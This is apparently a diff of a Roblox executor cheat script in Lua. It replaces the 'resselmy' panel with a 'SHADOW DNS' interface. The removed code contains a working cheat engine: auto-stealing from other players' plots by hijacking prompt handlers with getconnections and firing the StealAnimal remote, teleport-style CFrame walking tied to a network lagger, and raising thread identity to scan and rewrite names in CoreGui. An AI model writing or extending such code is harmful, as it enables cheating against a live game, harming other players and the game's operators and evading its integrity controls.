-local miniGrad = grad(miniBtn, L.white, L.white, 90)
-miniBtn.BackgroundColor3 = MINI.dark
-local miniSt = stroke(miniBtn, MINI.edge, 0, 1.5)
-local miniLabel = make("TextLabel", { Position = UDim2.new(0, 0, 0, 0), Size = UDim2.fromScale(1, 1), BackgroundTransparency = 1, Text = "ACTIVATE", TextColor3 = L.white, TextSize = 26, TextXAlignment = Enum.TextXAlignment.Center, TextYAlignment = Enum.TextYAlignment.Center, ZIndex = 4, Parent = miniBtn, _font = FONT.heavy })
-local miniDot = make("Frame", { AnchorPoint = Vector2.new(1, 0.5), Position = UDim2.new(1, -14, 0.5, 0), Size = UDim2.new(0, 9, 0, 9), BackgroundColor3 = L.off, BackgroundTransparency = 1, Visible = false, ZIndex = 4, Parent = miniBtn })
-corner(miniDot, R_FULL)
-pressFeedback(miniBtn, scaleOf(miniBtn), { hover = 1.02, press = 0.97 })
-
-----------------------------------------------------------------------
--- 17 · sizing (height from live content, so it never clips)
-----------------------------------------------------------------------
-
-local minimized = false
-local function expandedHeight()
-	local content = bodyLayout.AbsoluteContentSize.Y
-	local s = guiScale > 0 and guiScale or 1
-	content = content / s                       -- AbsoluteContentSize is post-UIScale
-	return HEADER_H + 2 + PADDING + math.ceil(content)
-end
-local function syncHeight(animated)
-	if minimized then return end
-	local goal = UDim2.new(0, CARD_W, 0, expandedHeight())
-	if animated then spring(card, "gentle", { Size = goal }) else card.Size = goal end
-end
-bodyLayout:GetPropertyChangedSignal("AbsoluteContentSize"):Connect(function()
-	if not minimized then card.Size = UDim2.new(0, CARD_W, 0, expandedHeight()) end
-end)
-
-local function setMinimized(state)
-	if state == minimized then return end
-	minimized = state
-	header.Visible = not state
-	body.Visible = not state
-	miniBar.Visible = state
-	if state then spring(card, "gentle", { Size = UDim2.new(0, MINI_W, 0, MINI_H) })
-	else spring(card, "gentle", { Size = UDim2.new(0, CARD_W, 0, expandedHeight()) }) end
-end
-
-----------------------------------------------------------------------
--- 18 · persistence (settings + window position)
-----------------------------------------------------------------------
-
-local cardOffset = Vector2.new(0, 0)
-local suppressSaveToast = true
-
-local function saveSettings()
-	local wrote = false
-	pcall(function()
-		if type(writefile) ~= "function" then return end
-		writefile(SAVE_PATH, HttpService:JSONEncode({
-			custom = Engine.custom, customPower = Engine.customPower, carryDelay = Engine.carryDelay, carryPower = Engine.carryPower,
-			scale = guiScale, auto = Engine.autoCarry and true or false, streamer = Engine.streamer and true or false,
-			cframeWalk = Engine.cframeWalk and true or false, autoSteal = Engine.autoSteal and true or false, activate = keybinds.activate.Name,
-			cardX = cardOffset.X, cardY = cardOffset.Y,
-		}))
-		wrote = true
-	end)
-	if suppressSaveToast then return end
-	if wrote then toast("ok", "✓", "Saved!", { key = "save" }) else toast("warn", "!", "Not saved · no file access", { key = "save" }) end
-end
-local function loadSettings()
-	local data = nil
-	pcall(function()
-		if type(isfile) == "function" and type(readfile) == "function" and isfile(SAVE_PATH) then data = HttpService:JSONDecode(readfile(SAVE_PATH)) end
-	end)
-	return data
-end
-
-local function setScale(s)
-	s = math.clamp(math.floor(s * 100 + 0.5) / 100, 0.5, 2.0)
-	guiScale = s
-	uiScale.Scale = s
-	toastScale.Scale = s
-	scaleValLbl.Text = string.format("%d%%", math.floor(s * 100 + 0.5))
-	syncHeight(false)
-	saveSettings()
-end
-scaleMinus.MouseButton1Click:Connect(function() setScale(guiScale - 0.1) end)
-scalePlus.MouseButton1Click:Connect(function() setScale(guiScale + 0.1) end)
-
-----------------------------------------------------------------------
--- 19 · active state + fault surface  (green = live, red = fault)
-----------------------------------------------------------------------
-
-local faulted, faultToast = false, nil
-local function paintToggles()
-	local label = faulted and "FAULT" or (Engine.running and "DESACTIVATE" or "ACTIVATE")
-	toggleLabel.Text = label miniLabel.Text = label
-	if faulted then
-		actGlow.BackgroundColor3 = L.bad spring(actGlow, "gentle", { BackgroundTransparency = 0.76 })
-		toggleGrad.Color = ColorSequence.new(L.bad, L.badDeep) miniGrad.Color = toggleGrad.Color
-		spring(toggle, "snappy", { BackgroundColor3 = L.bad }) spring(miniBtn, "snappy", { BackgroundColor3 = L.bad })
-		strokeTo(toggleSt, L.bad, 0, "snappy") strokeTo(miniSt, L.bad, 0, "snappy")
-		spring(toggleLabel, "snappy", { TextColor3 = L.white }) spring(miniLabel, "snappy", { TextColor3 = L.white }) spring(miniDot, "snappy", { BackgroundColor3 = L.white })
-	elseif Engine.running then
-		actGlow.BackgroundColor3 = L.good spring(actGlow, "gentle", { BackgroundTransparency = 0.72 })
-		toggleGrad.Color = ColorSequence.new(L.good, L.goodDeep) miniGrad.Color = toggleGrad.Color
-		spring(toggle, "snappy", { BackgroundColor3 = L.good }) spring(miniBtn, "snappy", { BackgroundColor3 = L.good })
-		strokeTo(toggleSt, L.good, 0, "snappy") strokeTo(miniSt, L.good, 0, "snappy")
-		spring(toggleLabel, "snappy", { TextColor3 = L.knobOn }) spring(miniLabel, "snappy", { TextColor3 = L.knobOn }) spring(miniDot, "snappy", { BackgroundColor3 = L.knobOn })
-	else
-		spring(actGlow, "gentle", { BackgroundTransparency = 1 })
-		toggleGrad.Color = ColorSequence.new(L.white, L.white) miniGrad.Color = toggleGrad.Color
-		spring(toggle, "snappy", { BackgroundColor3 = L.white }) spring(miniBtn, "snappy", { BackgroundColor3 = MINI.dark })
-		strokeTo(toggleSt, L.hair, 0.35, "snappy") strokeTo(miniSt, MINI.edge, 0, "snappy")
-		spring(toggleLabel, "snappy", { TextColor3 = L.black }) spring(miniLabel, "snappy", { TextColor3 = L.white }) spring(miniDot, "snappy", { BackgroundColor3 = L.off })
-	end
-end
-local function setEnabled(on)
-	if on == Engine.running then return end
-	if on then Engine.start() else Engine.stop() end
-	paintToggles()
-	if on then actGlow.Size = UDim2.fromScale(1, 1) spring(actGlow, "bouncy", { Size = UDim2.new(1, 12, 1, 12) }) end
-end
-
-task.spawn(function()
-	local lastSeen, resolvingToast = nil, nil
-	while screenGui and screenGui.Parent do
-		local err = Engine.lastError or ENV.__resselmy_fault
-		if type(err) ~= "string" or err == "" then err = nil end
-		if err ~= lastSeen then
-			lastSeen = err faulted = (err ~= nil)
-			if faultToast then closeToast(faultToast) faultToast = nil end
-			if err then faultToast = toast("alarm", "!", "Send failed · " .. err, { key = "fault", dwell = false }) else toast("ok", "✓", "Recovered", { key = "fault-clear" }) end
-			paintToggles()
-		end
-		if Engine.resolving and not resolvingToast then resolvingToast = toast("info", "~", "Resolving remote…", { key = "resolve", dwell = false })
-		elseif not Engine.resolving and resolvingToast then closeToast(resolvingToast) resolvingToast = nil end
-		task.wait(0.15)
-	end
-end)
-
-----------------------------------------------------------------------
--- 20 · value wiring
-----------------------------------------------------------------------
-
-customBox.FocusLost:Connect(function()
-	local v, ok = parseDelay(customBox.Text, Engine.custom)
-	Engine.custom = v customBox.Text = string.format("%g", Engine.custom) applyActive()
-	if ok then saveSettings() else toast("warn", "!", "Delay unchanged · not a number", { key = "parse" }) end
-end)
-powerBox.FocusLost:Connect(function()
-	local v, ok = parsePowerM(powerBox.Text, Engine.customPower)
-	Engine.customPower = v powerBox.Text = string.format("%g", Engine.customPower / 1000000) applyActive()
-	if ok then saveSettings() else toast("warn", "!", "Power unchanged · not a number", { key = "parse" }) end
-end)
-
-toggle.MouseButton1Click:Connect(function() setEnabled(not Engine.running) end)
-miniBtn.MouseButton1Click:Connect(function() setEnabled(not Engine.running) end)
-minBtn.MouseButton1Click:Connect(function() setMinimized(true) end)
-do
-	local downPos, moved = nil, false
-	local function isPtr(i) return i.UserInputType == Enum.UserInputType.MouseButton1 or i.UserInputType == Enum.UserInputType.Touch end
-	miniLogo.InputBegan:Connect(function(i) if isPtr(i) then downPos, moved = i.Position, false end end)
-	UserInputService.InputChanged:Connect(function(i)
-		if downPos and (i.UserInputType == Enum.UserInputType.MouseMovement or i.UserInputType == Enum.UserInputType.Touch) and (i.Position - downPos).Magnitude > 6 then moved = true end
-	end)
-	UserInputService.InputEnded:Connect(function(i) if isPtr(i) and downPos then task.defer(function() downPos = nil end) end end)
-	miniLogo.MouseButton1Click:Connect(function() if not moved and not MINI.locked then setMinimized(false) end end)
-end
-keyRow.MouseButton1Click:Connect(function() capturing = "activate" toast("info", "~", "Press a key · Esc cancels", { key = "bind" }) keyVal.Text = "PRESS KEY" keyVal.TextColor3 = L.info strokeTo(keyRowSt, L.info, 0, "snappy") end)
-
-----------------------------------------------------------------------
--- 20b · life (visual only): pulsing red border, breathing logo
-----------------------------------------------------------------------
-
-do
-	local cardStroke = card:FindFirstChildOfClass("UIStroke")
-	local logoScales = {}
-	for _, b in ipairs({ minBtn, miniLogo }) do logoScales[#logoScales + 1] = scaleOf(b, 1) end
-	local conn
-	conn = RunService.Heartbeat:Connect(function()
-		if not screenGui.Parent then conn:Disconnect() return end
-		local t = os.clock()
-		local k = (math.sin(t * 2.2) + 1) / 2
-		if cardStroke then
-			cardStroke.Color = L.accentDeep:Lerp(L.accent, k)
-			cardStroke.Thickness = 1.6 + 1.2 * k
-			cardStroke.Transparency = 0
-		end
-		local s = 1 + 0.045 * math.sin(t * 2.6)
-		for _, sc in ipairs(logoScales) do sc.Scale = s end
-	end)
-end
-
-----------------------------------------------------------------------
--- 21 · drag (card + position persistence)
-----------------------------------------------------------------------
-
-do
-	local dragging, dragStart, startPos = false, nil, nil
-	local function beginDrag(input) if MINI.locked then return end dragging, dragStart, startPos = true, input.Position, card.Position end
-	header.InputBegan:Connect(function(i) if i.UserInputType == Enum.UserInputType.MouseButton1 or i.UserInputType == Enum.UserInputType.Touch then beginDrag(i) end end)
-	miniLogo.InputBegan:Connect(function(i) if i.UserInputType == Enum.UserInputType.MouseButton1 or i.UserInputType == Enum.UserInputType.Touch then beginDrag(i) end end)
-	UserInputService.InputChanged:Connect(function(i)
-		if dragging and (i.UserInputType == Enum.UserInputType.MouseMovement or i.UserInputType == Enum.UserInputType.Touch) then
-			local d = i.Position - dragStart
-			card.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + d.X, startPos.Y.Scale, startPos.Y.Offset + d.Y)
-		end
-	end)
-	UserInputService.InputEnded:Connect(function(i)
-		if (i.UserInputType == Enum.UserInputType.MouseButton1 or i.UserInputType == Enum.UserInputType.Touch) and dragging then
-			dragging = false cardOffset = Vector2.new(card.Position.X.Offset, card.Position.Y.Offset) saveSettings()
-		end
-	end)
-end
-
-----------------------------------------------------------------------
--- 22 · keybind capture (Esc cancels)
-----------------------------------------------------------------------
-
-local function refreshKey()
-	if capturing then keyVal.Text = "PRESS KEY" keyVal.TextColor3 = L.info strokeTo(keyRowSt, L.info, 0, "snappy")
-	else keyVal.Text = keybinds.activate.Name keyVal.TextColor3 = L.text strokeTo(keyRowSt, L.fieldStroke, 0, "snappy") end
-end
-local function isKeyOrGamepad(i)
-	return i.UserInputType == Enum.UserInputType.Keyboard
-		or i.UserInputType == Enum.UserInputType.Gamepad1 or i.UserInputType == Enum.UserInputType.Gamepad2
-		or i.UserInputType == Enum.UserInputType.Gamepad3 or i.UserInputType == Enum.UserInputType.Gamepad4
-end
-UserInputService.InputBegan:Connect(function(input, processed)
-	if not isKeyOrGamepad(input) then return end
-	if capturing then
-		if input.KeyCode == Enum.KeyCode.Escape then
-			capturing = nil refreshKey() closeByKey("bind") toast("info", "~", "Bind cancelled", { key = "bound" })
-			return
-		end
-		if input.KeyCode ~= Enum.KeyCode.Unknown then
-			keybinds.activate = input.KeyCode capturing = nil refreshKey() closeByKey("bind")
-			toast("ok", "✓", "Bound to " .. keybinds.activate.Name, { key = "bound" }) saveSettings()
-		end
-		return
-	end
-	if processed and input.UserInputType == Enum.UserInputType.Keyboard then return end
-	if input.KeyCode == keybinds.activate then setEnabled(not Engine.running) end
-end)
-
-----------------------------------------------------------------------
--- 23 · AUTO SWITCH ON CARRY logic
-----------------------------------------------------------------------
-
-local function paintAuto()
-	if autoToggle then autoToggle.set(Engine.autoCarry, true) end
-	carryRow.Visible = Engine.autoCarry
-	autoContainer.Size = UDim2.new(1, 0, 0, Engine.autoCarry and (ROW_H + 8 + ROW_H) or ROW_H)
-	syncHeight(true)
-end
-local function applyCarry()
-	local want = Engine.autoCarry and stealingNow()
-	if want ~= Engine.carry then Engine.carry = want applyActive() end
-end
-local function setAuto(on) Engine.autoCarry = on paintAuto() applyCarry() saveSettings() end
-if LocalPlayer then LocalPlayer:GetAttributeChangedSignal("Stealing"):Connect(applyCarry) end
-autoToggle = switchRow(autoRowBox, 0, "Switch automatically", Engine.autoCarry, setAuto)
-
-carryBox.FocusLost:Connect(function()
-	local v, ok = parseDelay(carryBox.Text, Engine.carryDelay)
-	Engine.carryDelay = v carryBox.Text = string.format("%g", Engine.carryDelay) if Engine.carry then applyActive() end
-	if ok then saveSettings() else toast("warn", "!", "Carry delay unchanged", { key = "parse" }) end
-end)
-carryPowerBox.FocusLost:Connect(function()
-	local v, ok = parsePowerM(carryPowerBox.Text, Engine.carryPower)
-	Engine.carryPower = v carryPowerBox.Text = string.format("%g", Engine.carryPower / 1000000) if Engine.carry then applyActive() end
-	if ok then saveSettings() else toast("warn", "!", "Carry size unchanged", { key = "parse" }) end
-end)
-
-----------------------------------------------------------------------
--- 24 · CFrame walk — 7 studs / 0.1s along MOVE direction,
---      only while you are moving AND the lagger (DNS) is active.
-----------------------------------------------------------------------
-
-task.spawn(function()
-	while screenGui and screenGui.Parent do
-		if not Engine.cframeWalk then task.wait(0.1) continue end
-		if not Engine.running then task.wait(0.1) continue end   -- only active while DNS is on
-		local hum, root = charParts()
-		if hum and root then
-			local md = hum.MoveDirection
-			if md.Magnitude > 0.1 then                           -- only moves if you move
-				pcall(function() root.CFrame = root.CFrame + md.Unit * (Engine.carry and WALK_CARRY_STUDS or WALK_STUDS) end)
-			end
-		end
-		task.wait(WALK_DELAY)
-	end
-end)
-local function setCframeWalk(on)
-	Engine.cframeWalk = on
-	if on then toast("ok", "✓", Engine.running and "CFrame walk on" or "CFrame walk on · needs DNS", { key = "walk" })
-	else toast("info", "~", "CFrame walk off", { key = "walk" }) end
-	saveSettings()
-end
-walkToggle = switchRow(autoMationBox, 0, "CFrame walk", Engine.cframeWalk, setCframeWalk)
-
-----------------------------------------------------------------------
--- 24b · AUTO STEAL (engine from AutoSteal_resselmy, runs without its own GUI)
-----------------------------------------------------------------------
-
-local autoStealToggle
-local setAutoSteal
-do
-	local RS = game:GetService("RunService")
-	local RepStorage = game:GetService("ReplicatedStorage")
-	local LP = Players.LocalPlayer
-	local Steal = { Enabled = false, Radius = 61, TriggerRadius = 14, Duration = 1.3, Mode = "NX1", Data = {} }
-	local isStealing = false
-	local stopTime, stopRadius = 0.96, 9
-	local stealConn = nil
-
-	-- floating long rounded bar (progress + percentage only). Draggable, can be pushed past the screen edge.
-	local gauge = make("TextButton", { Name = "AutoStealBar", AnchorPoint = Vector2.new(0.5, 0), Position = UDim2.new(0.5, 0, 0, 110), Size = UDim2.new(0, 260, 0, 36), BackgroundColor3 = L.card, BackgroundTransparency = 0.1, Text = "", AutoButtonColor = false, ClipsDescendants = true, Visible = false, ZIndex = 300, Parent = screenGui })
-	corner(gauge, 12)
-	stroke(gauge, L.accent, 0, 2)
-	local fill = make("Frame", { Size = UDim2.new(0, 0, 1, 0), BackgroundColor3 = L.accent, BackgroundTransparency = 0.2, ZIndex = 301, Parent = gauge })
-	local pct = make("TextLabel", { Size = UDim2.fromScale(1, 1), BackgroundTransparency = 1, Text = "0%", TextColor3 = L.white, TextSize = 18, TextXAlignment = Enum.TextXAlignment.Center, TextYAlignment = Enum.TextYAlignment.Center, ZIndex = 303, Parent = gauge, _font = FONT.heavy })
-	local function setProg(p)
-		fill.Size = UDim2.new(p, 0, 1, 0)
-		pct.Text = math.floor(p * 100) .. "%"
-	end
-	do -- drag (no clamping: it may leave the screen)
-		local dragging, dragStart, startPos = false, nil, nil
-		gauge.InputBegan:Connect(function(i)
-			if i.UserInputType == Enum.UserInputType.MouseButton1 or i.UserInputType == Enum.UserInputType.Touch then
-				dragging, dragStart, startPos = true, i.Position, gauge.Position
-			end
+	-- play intro song
+	task.spawn(function()
+		local ok, err = pcall(function()
+			local old = SoundService:FindFirstChild("ANASPanelMusic")
+			if old then old:Destroy() end
+			local id = resolveIntroMusicId()
+			local music = Instance.new("Sound")
+			music.Name = "ANASPanelMusic"
+			music.SoundId = id
+			music.Volume = INTRO_MUSIC_VOLUME
+			music.Looped = false
+			music.Parent = SoundService
+			music.Ended:Once(function() music:Destroy() end)
+			music:Play()
 		end)
-		UserInputService.InputChanged:Connect(function(i)
-			if dragging and (i.UserInputType == Enum.UserInputType.MouseMovement or i.UserInputType == Enum.UserInputType.Touch) then
-				local d = i.Position - dragStart
-				gauge.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + d.X, startPos.Y.Scale, startPos.Y.Offset + d.Y)
-			end
-		end)
-		UserInputService.InputEnded:Connect(function(i)
-			if i.UserInputType == Enum.UserInputType.MouseButton1 or i.UserInputType == Enum.UserInputType.Touch then dragging = false end
-		end)
-	end
+		if not ok then warn("[SHADOW DNS] Music: " .. tostring(err)) end
+	end)
 
-	local function isMyPlot(name)
-		local plot = workspace:FindFirstChild("Plots") and workspace.Plots:FindFirstChild(name)
-		if not plot then return false end
-		local sign = plot:FindFirstChild("PlotSign")
-		local yb = sign and sign:FindFirstChild("YourBase")
-		return yb and yb:IsA("BillboardGui") and yb.Enabled
-	end
-
-	local function findNearest()
-		local root = LP.Character and LP.Character:FindFirstChild("HumanoidRootPart")
-		if not root then return end
-		local plots = workspace:FindFirstChild("Plots")
-		if not plots then return end
-		local best, bestDist, bestName = nil, math.huge, nil
-		for _, plot in ipairs(plots:GetChildren()) do
-			if isMyPlot(plot.Name) then continue end
-			local pods = plot:FindFirstChild("AnimalPodiums")
-			if not pods then continue end
-			for _, pod in ipairs(pods:GetChildren()) do
+	local loadingFinished = false
+	local function finishLoading()
+		if loadingFinished then return end
+		loadingFinished = true
+		if not loadingOverlay.Parent then return end
+		loadingStatus.Text = "READY"
+		local fade = TweenService:Create(loadingOverlay, TweenInfo.new(0.22, Enum.EasingStyle.Quad), {
+			BackgroundTransparency = 1
+		})
+		for _, obj in ipairs(loadingOverlay:GetDescendants()) do
+			if obj:IsA("GuiObject") then
 				pcall(function()
-					local spawn = pod.Base and pod.Base:FindFirstChild("Spawn")
-					if spawn then
-						local dist = (spawn.Position - root.Position).Magnitude
-						if dist < bestDist and dist <= Steal.TriggerRadius then
-							local att = spawn:FindFirstChild("PromptAttachment")
-							if att then
-								for _, c in ipairs(att:GetChildren()) do
-									if c:IsA("ProximityPrompt") and c.ActionText and c.ActionText:find("Steal") then
-										best, bestDist, bestName = c, dist, pod.Name
-										break
-									end
-								end
-							end
-						end
+					if obj:IsA("TextLabel") or obj:IsA("TextButton") then
+						TweenService:Create(obj, TweenInfo.new(0.18), {
+							TextTransparency = 1, BackgroundTransparency = 1
+						}):Play()
+					elseif obj:IsA("ImageLabel") then
+						TweenService:Create(obj, TweenInfo.new(0.18), { ImageTransparency = 1 }):Play()
+					else
+						TweenService:Create(obj, TweenInfo.new(0.18), { BackgroundTransparency = 1 }):Play()
 					end
 				end)
 			end
 		end
-		return best, bestName
-	end
-
-	local doSteal
-	doSteal = function(prompt, name)
-		if isStealing then return end
-		if not Steal.Data[prompt] then
-			Steal.Data[prompt] = { hold = {}, trigger = {}, ready = true }
-			pcall(function()
-				if getconnections then
-					for _, c in ipairs(getconnections(prompt.PromptButtonHoldBegan)) do
-						if c.Function then table.insert(Steal.Data[prompt].hold, c.Function) end
-					end
-					for _, c in ipairs(getconnections(prompt.Triggered)) do
-						if c.Function then table.insert(Steal.Data[prompt].trigger, c.Function) end
-					end
-				end
-			end)
-		end
-		local data = Steal.Data[prompt]
-		if not data.ready then return end
-		data.ready = false
-		isStealing = true
-
-		task.spawn(function()
-			for _, f in ipairs(data.hold) do task.spawn(f) end
-			local start = tick()
-			local stopAt = Steal.Mode == "NX2" and 0.80 or 0.90
-			local fired = false
-
-			while isStealing and Steal.Enabled do
-				local el = tick() - start
-				if el >= stopTime then break end
-				setProg(math.clamp(el / Steal.Duration, 0, 1))
-				if not prompt.Parent then break end
-				local hrp = LP.Character and LP.Character:FindFirstChild("HumanoidRootPart")
-				if hrp and (hrp.Position - prompt.Parent.Parent.Position).Magnitude > Steal.Radius then break end
-				task.wait()
-			end
-
-			setProg(stopAt)
-			local t2 = tick()
-			while isStealing and Steal.Enabled do
-				if tick() - t2 > 2.2 then
-					data.ready = true
-					isStealing = false
-					setProg(0)
-					local np, nn = findNearest()
-					if np then doSteal(np, nn) end
-					return
-				end
-				if not prompt.Parent then break end
-				local hrp = LP.Character and LP.Character:FindFirstChild("HumanoidRootPart")
-				if hrp then
-					local d = (hrp.Position - prompt.Parent.Parent.Position).Magnitude
-					if d <= stopRadius then break end
-					if d > Steal.Radius then
-						data.ready = true
-						isStealing = false
-						setProg(0)
-						return
-					end
-				end
-				task.wait()
-			end
-
-			if isStealing and Steal.Enabled then
-				local fs = tick()
-				local fd = math.max(Steal.Duration - stopTime, 0.05)
-				while true do
-					local fp = math.clamp((tick() - fs) / fd, 0, 1)
-					setProg(stopAt + fp * (1 - stopAt))
-					if fp >= 1 and not fired then
-						fired = true
-						pcall(function()
-							for _, f in ipairs(data.trigger) do task.spawn(f) end
-							local r = RepStorage:FindFirstChild("StealAnimal")
-							if r and name then r:FireServer(name) end
-							if prompt then prompt:Fire() end
-						end)
-						break
-					end
-					task.wait()
-				end
-			end
-
-			setProg(0)
-			data.ready = true
-			isStealing = false
+		fade:Play()
+		fade.Completed:Once(function()
+			pcall(function() introGui:Destroy() end)
 		end)
 	end
-
-	local function startSteal()
-		if stealConn then return end
-		stealConn = RS.Heartbeat:Connect(function()
-			if not Steal.Enabled or isStealing then return end
-			local root = LP.Character and LP.Character:FindFirstChild("HumanoidRootPart")
-			if not root then return end
-			local p, n = findNearest()
-			if p then doSteal(p, n) end
-		end)
+	skipLoading.MouseButton1Click:Connect(finishLoading)
+	-- wait until skip or timer; panel shows right after playIntro returns
+	local t0 = os.clock()
+	while not loadingFinished and (os.clock() - t0) < 3.8 do
+		task.wait(0.05)
 	end
-
-	local function stopSteal()
-		if stealConn then stealConn:Disconnect() stealConn = nil end
-		isStealing = false
-		setProg(0)
-	end
-
-	setAutoSteal = function(on)
-		Steal.Enabled = on
-		Engine.autoSteal = on and true or false
-		gauge.Visible = on
-		if on then startSteal() toast("ok", "✓", "Auto steal on", { key = "autosteal" })
-		else stopSteal() toast("info", "~", "Auto steal off", { key = "autosteal" }) end
-		saveSettings()
-	end
-end
-autoStealToggle = switchRow(autoMationBox, 34, "Auto Steal", false, setAutoSteal)
-
-----------------------------------------------------------------------
--- 25 · STREAMER MODE (OG name mask, FPS-fixed cadences)
-----------------------------------------------------------------------
-
-local streamerOn = false
-local streamGradients = {}
-local MASK_TEXT = "resselmy dns"
-
-local frostTargets = { verContainer, autoContainer }
-local frostPanels = {}
-for i = 1, #frostTargets do
-	local p = make("Frame", { Name = "Frost", BackgroundColor3 = L.ctrlHi, BackgroundTransparency = 0, Active = true, Visible = false, ZIndex = 40, Parent = card })
-	corner(p, R_FIELD)
-	grad(p, L.ctrlHi, L.ctrl, 115)
-	frostPanels[i] = p
+	finishLoading()
 end
 
-local maskedEntries = {}
-local function elevateIdentity()
-	if type(setthreadidentity) == "function" then pcall(setthreadidentity, 8) end
-	if type(setidentity) == "function" then pcall(setidentity, 8) end
-	if type(syn) == "table" and type(syn.set_thread_identity) == "function" then pcall(syn.set_thread_identity, 8) end
+
+local W = 300
+local HEAD = 52
+
+local screen = mk("ScreenGui", {
+	Name = "SHADOW_DNS_UI",
+	ResetOnSpawn = false,
+	DisplayOrder = 2147483000,
+	IgnoreGuiInset = true,
+})
+
+local shell = mk("Frame", {
+	Position = startPos,
+	Size = UDim2.fromOffset(W, 120),
+	BackgroundColor3 = COL.panel,
+	BorderSizePixel = 0,
+	Active = true,
+	ClipsDescendants = true,
+	Parent = screen,
+})
+round(shell, 18)
+local uiScale = mk("UIScale", { Scale = S.scale / 100, Parent = shell })
+mk("UIStroke", { Color = COL.stroke, Thickness = 1.5, Transparency = 0.35, Parent = shell })
+addMovingBlueLines(shell, 6)
+
+local veil = mk("Frame", {
+	Size = UDim2.fromScale(1, 1),
+	BackgroundColor3 = COL.bg,
+	BackgroundTransparency = 0.25,
+	BorderSizePixel = 0,
+	Active = false,
+	ZIndex = 1,
+	Parent = shell,
+})
+round(veil, 18)
+mk("UIGradient", {
+	Color = ColorSequence.new({
+		ColorSequenceKeypoint.new(0, Color3.fromRGB(80, 8, 14)),
+		ColorSequenceKeypoint.new(0.5, Color3.fromRGB(32, 4, 8)),
+		ColorSequenceKeypoint.new(1, Color3.fromRGB(14, 2, 4)),
+	}),
+	Rotation = 135,
+	Parent = veil,
+})
+
+local top = mk("Frame", {
+	Size = UDim2.new(1, 0, 0, HEAD),
+	BackgroundTransparency = 1,
+	ZIndex = 3,
+	Parent = shell,
+})
+
+mk("TextLabel", {
+	BackgroundTransparency = 1,
+	Text = "SHADOW DNS",
+	TextSize = 17,
+	TextColor3 = COL.redLite,
+	Font = Enum.Font.GothamBlack,
+	TextXAlignment = Enum.TextXAlignment.Left,
+	Position = UDim2.fromOffset(14, 0),
+	Size = UDim2.new(0, 160, 1, 0),
+	ZIndex = 4,
+	Parent = top,
+})
+
+local function headBtn(x, text, w)
+	local b = mk("TextButton", {
+		BackgroundColor3 = COL.btn,
+		BorderSizePixel = 0,
+		AutoButtonColor = false,
+		Text = text,
+		TextSize = 13,
+		TextColor3 = COL.redLite,
+		Font = Enum.Font.GothamBold,
+		Position = UDim2.new(1, x, 0.5, -16),
+		Size = UDim2.fromOffset(w or 36, 32),
+		ZIndex = 5,
+		Parent = top,
+	})
+	round(b, 12)
+	mk("UIStroke", { Color = COL.stroke, Thickness = 1.2, Transparency = 0.25, Parent = b })
+	return b
 end
-local function maskName(s, uname, disp)
-	local out, i, n = {}, 1, #s
-	local mlen = #MASK_TEXT
-	while i <= n do
-		if string.sub(s, i, i + mlen - 1) == MASK_TEXT then out[#out + 1] = MASK_TEXT i = i + mlen
-		elseif uname ~= "" and string.sub(s, i, i + #uname - 1) == uname then out[#out + 1] = MASK_TEXT i = i + #uname
-		elseif disp ~= "" and string.sub(s, i, i + #disp - 1) == disp then out[#out + 1] = MASK_TEXT i = i + #disp
-		else out[#out + 1] = string.sub(s, i, i) i = i + 1 end
-	end
-	return table.concat(out)
+
+local plusBtn = headBtn(-44, "+", 36)
+local pinBtn = headBtn(-86, "🔒", 36)
+local gearBtn = headBtn(-134, "⚙️", 42)
+
+local action = mk("TextButton", {
+	Position = UDim2.fromOffset(14, HEAD + 4),
+	Size = UDim2.new(1, -28, 0, 44),
+	AutoButtonColor = false,
+	Text = "ACTIVE",
+	TextSize = 16,
+	TextColor3 = COL.ink,
+	Font = Enum.Font.GothamBlack,
+	BackgroundColor3 = COL.pill,
+	BorderSizePixel = 0,
+	ZIndex = 6,
+	Parent = shell,
+})
+round(action, 22)
+
+local powerBody = mk("Frame", {
+	Position = UDim2.fromOffset(0, HEAD + 56),
+	Size = UDim2.new(1, 0, 0, 90),
+	BackgroundTransparency = 1,
+	Visible = false,
+	ClipsDescendants = true,
+	ZIndex = 3,
+	Parent = shell,
+})
+addMovingBlueLines(powerBody, 4)
+
+local setBody = mk("Frame", {
+	Position = UDim2.fromOffset(0, HEAD + 56),
+	Size = UDim2.new(1, 0, 0, 210),
+	BackgroundTransparency = 1,
+	Visible = false,
+	ClipsDescendants = true,
+	ZIndex = 3,
+	Parent = shell,
+})
+addMovingBlueLines(setBody, 5)
+
+local function row(parent, y, h)
+	local f = mk("Frame", {
+		Position = UDim2.fromOffset(14, y),
+		Size = UDim2.new(1, -28, 0, h or 32),
+		BackgroundColor3 = COL.slot,
+		BackgroundTransparency = 0.15,
+		BorderSizePixel = 0,
+		ZIndex = 4,
+		Parent = parent,
+	})
+	round(f, 10)
+	mk("UIStroke", { Color = COL.line, Thickness = 1, Transparency = 0.45, Parent = f })
+	return f
 end
--- scanCore=false skips CoreGui (its big tree); names there change rarely, so we
--- walk it only occasionally. PlayerGui + characters carry most live name labels.
-local function maskRoots(scanCore)
-	local roots = {}
-	local okPg, pg = pcall(function() return LocalPlayer and LocalPlayer:FindFirstChildOfClass("PlayerGui") end)
-	if okPg and pg then roots[#roots + 1] = pg end
-	if scanCore then roots[#roots + 1] = CoreGuiService end
-	local okPl, players = pcall(function() return Players:GetPlayers() end)
-	if okPl and players then
-		for _, plr in ipairs(players) do local char = plr.Character if char then roots[#roots + 1] = char end end
-	end
-	return roots
+
+local function tag(parent, text)
+	return mk("TextLabel", {
+		BackgroundTransparency = 1, Text = text, TextSize = 10, TextColor3 = COL.dim,
+		Font = Enum.Font.GothamBold, TextXAlignment = Enum.TextXAlignment.Left,
+		Position = UDim2.fromOffset(12, 0), Size = UDim2.new(0, 90, 1, 0),
+		ZIndex = 5, Parent = parent,
+	})
 end
-local function maskScan(scanCore)
-	if not LocalPlayer then return end
-	local uname = LocalPlayer.Name or ""
-	if uname == "" then return end
-	local okD, disp = pcall(function() return LocalPlayer.DisplayName end)
-	disp = (okD and type(disp) == "string") and disp or ""
-	for obj, entry in pairs(maskedEntries) do
-		if not obj.Parent then
-			if entry.grad then pcall(function() entry.grad:Destroy() end) end
-			if entry.original ~= nil then pcall(function() obj.Text = entry.original end) end
-			maskedEntries[obj] = nil
+
+local pRow = row(powerBody, 0, 36)
+tag(pRow, "POWER")
+local powerBox = mk("TextBox", {
+	Position = UDim2.new(1, -94, 0.5, -13), Size = UDim2.fromOffset(82, 26),
+	BackgroundColor3 = COL.bg, BorderSizePixel = 0,
